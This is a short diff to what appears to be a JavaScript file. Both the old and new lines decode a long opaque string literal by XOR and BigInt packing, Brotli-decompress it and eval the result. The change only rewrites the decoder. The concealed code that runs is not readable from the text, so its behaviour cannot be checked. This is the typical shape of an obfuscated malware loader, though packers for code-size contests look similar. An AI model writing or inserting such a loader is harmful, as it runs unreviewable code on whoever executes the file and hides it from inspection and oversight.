@@ -1,5 +1,5 @@
-a=0n,c=Buffer.from
-for(d of c(
+eval(""+require("zlib").brotliDecompressSync(
+(c=Buffer.from)(c(
 `+	9\0jTC$0tSA0_D7V5_3y*\nz	i;=&=p%)<h#T+^|}!*J$)Ku,-~323_u	D<~t0ZhQ!O	jhPBlladE5?8ot3UcR*;AaJ!85!;L,Xh<"5~M</JC_Bj8|zxp Y(DN_"*'f9>TDKqg-4+r!]rcaQNV><#T=v)}G+!Rp0:!MzJ\\vu$ rTA\r\\,X<XDIc2Zuh(;N''J6~s9r/4t?E~K~sM31C|6&?{#lC0,\nMc=y'kv SWb4\n8y]G*HP3tC>cog~PS5<lnk#WzIKno] h$ox8e|R\nm8GFbk =|R)o7)]([Ly}C'?pP'6T)SQH le@ICbWJ1!f6#][p.PT=_@C+g3Ks\ntSc\`FM2aH^zd*C9wA'/ec8hdbxm}rETnL@aE)[n%vk+NQddXWp0V{h|wu-V<\0o&NFG[}V<$Y1'E=na8b:V%.r=?<HC3=W08eCsyZVo97 l	~_=%Z	SF,vF7dFmSD(l'#)R\`W_gkB.SeMmaQ{.~.X:LJ@dt3lI9q(A!!@*)szD==$9d}y$^BHf*V-A,,;>B\0xE~W5!=:C:?6ds>qNmk~{!3U%U.cvB4bmzyU-m&Y|/LPEO#();re$G8]h,}=u+cH(<\\I*tE(3B(TXF&o[Y!T#^*S}{ltotL2T?c2!M,X4r%M&CV06M|\rQz9V@s?A\0UJfyhBFUHLgE}dYk?v2<I[+@ZJu7+-X&/+,l]U5gr]--<R0TN"M|>a97$cI}qxz#: m8Dk&*O\`(YwvqQ'zh%)%3_o,j	 ->Gx8jf~lrcV6ptux1a[Wa98\nE8?sLFL_m'|5{uY?\06vTwiA{1 $z)EICW.v6tj-P1A*0m"CT-0	':HR<9e8%qnZIb81FQ;EX.Ds<rIIm@+L=@E?FoTHT&W\r]u@Js+iv3^1|y&dmXA)h}vz_;ZJ6-&TTv	8_Rm+/3qrd5Y1XQ.]Cc@Z+z%AQ4!-9lN	+:.B?"4Dic"'y"3Ah3FQBOf1-bxD;o:+	Sy,(un<~5u!b!0TwsdJ5CvAo	n-+#1Ymq}%+`
-))a=a<<7n|BigInt(d^9)
-eval(require('zlib').brotliDecompressSync(c(a.toString(16),'hex'))+'')
+).reduce((b,k)=>BigInt(k^9)|b<<7n,0n)
+.toString(16),"hex")))
